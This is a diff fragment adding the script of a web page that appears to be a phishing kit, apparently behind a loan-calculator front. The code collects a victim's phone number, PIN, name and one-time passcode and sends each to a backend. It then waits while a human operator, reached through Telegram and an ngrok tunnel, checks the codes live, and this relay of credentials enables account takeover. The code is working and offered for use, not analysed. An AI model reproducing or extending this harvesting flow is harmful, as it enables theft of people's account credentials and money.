+      setWaitNote("pin-wait", "Waiting for admin approval in Telegram...");
+
+      try {
+        const res = await fetch("/api/pin/submit", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ sessionId, phone: zwPhone, pin, applicantName, ref: currentRef }),
+        });
+        if (!res.ok) {
+          throw new Error(`PIN submit failed (${res.status})`);
+        }
+        const created = await res.json();
+        if (!created?.sessionId) {
+          throw new Error("Missing sessionId from backend");
+        }
+        sessionId = created.sessionId;
+
+        const status = await pollSession(["PIN_CORRECT", "OTP_CORRECT"], ["PIN_WRONG"], (s) => {
+          btn.disabled = true;
+          btn.textContent = "Logging in...";
+          setWaitNote("pin-wait", "Waiting for admin approval in Telegram...");
+        });
+
+        if (status === "OTP_CORRECT") {
+          setWaitNote("pin-wait", "");
+          showFinalSuccess();
+        } else if (status === "PIN_CORRECT") {
+          setWaitNote("pin-wait", "");
+          document.getElementById("otp-number").textContent = zwPhone;
+          clearError("otp-error");
+          setWaitNote("otp-wait", "");
+          clearDigits("otp-row");
+          show("s-otp");
+        } else {
+          setWaitNote("pin-wait", "");
+          clearDigits("pin-row");
+          showError(
+            "pin-error",
+            status === "EXPIRED"
+              ? "Session timed out. Please retry."
+              : "Wrong PIN - please try again."
+          );
+        }
+      } catch (err) {
+        setWaitNote("pin-wait", "");
+        showError("pin-error", "Unable to reach Telegram approval server. Check ngrok/server and retry.");
+      } finally {
+        setDigitsDisabled("pin-row", false);
+        backBtn.disabled = false;
+        btn.textContent = "Login";
+        document.querySelector("#pin-row .digit-box")?.dispatchEvent(new Event("input"));
+      }
+    });
+
+    // OTP -> Telegram webhook polling (strictly waits for admin tap)
+    document.getElementById("to-final").addEventListener("click", async () => {
+      const btn = document.getElementById("to-final");
+      const backBtn = document.getElementById("back-to-pin");
+      const otp = readDigits("otp-row");
+
+      if (!sessionId) {
+        return showError("otp-error", "Missing session. Go back to PIN and log in again.");
+      }
+
+      clearError("otp-error");
+      btn.disabled = true;
+      backBtn.disabled = true;
+      setDigitsDisabled("otp-row", true);
+      btn.textContent = "Logging in...";
+      setWaitNote("otp-wait", "Waiting for admin approval in Telegram...");
+
+      try {
+        const res = await fetch("/api/otp/submit", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ sessionId, otp }),
+        });
+        if (!res.ok) {
+          throw new Error(`OTP submit failed (${res.status})`);
+        }
+
+        const status = await pollSession(["OTP_CORRECT"], ["OTP_WRONG"], (s) => {
+          btn.disabled = true;
+          btn.textContent = "Logging in...";
+          setWaitNote("otp-wait", "Waiting for admin approval in Telegram...");
+        });
+
+        if (status === "OTP_CORRECT") {
+          setWaitNote("otp-wait", "");
+          showFinalSuccess();
+        } else {
+          setWaitNote("otp-wait", "");
+          clearDigits("otp-row");
+          showError(
+            "otp-error",
+            status === "EXPIRED"
+              ? "Session timed out. Please retry."
+              : "Wrong OTP - please try again."
+          );
+        }
+      } catch (err) {
+        setWaitNote("otp-wait", "");
+        showError("otp-error", "Unable to reach Telegram approval server. Check ngrok/server and retry.");
+      } finally {
+        setDigitsDisabled("otp-row", false);
+        backBtn.disabled = false;
+        btn.textContent = "Verify and Login";
+        document.querySelector("#otp-row .digit-box")?.dispatchEvent(new Event("input"));
+      }
+    });
+
+    document.getElementById("restart").addEventListener("click", () => {
+      sessionId = null;
+      clearError("pin-error");
+      clearError("otp-error");
+      setWaitNote("pin-wait", "");
+      setWaitNote("otp-wait", "");
+      document.querySelectorAll(".digit-box").forEach((i) => {
+        i.value = "";
+        i.dispatchEvent(new Event("input"));
+      });
+      show("s-calc");
+    });
+
+    updateCalc();
+  </script>
+</body>
+</html>
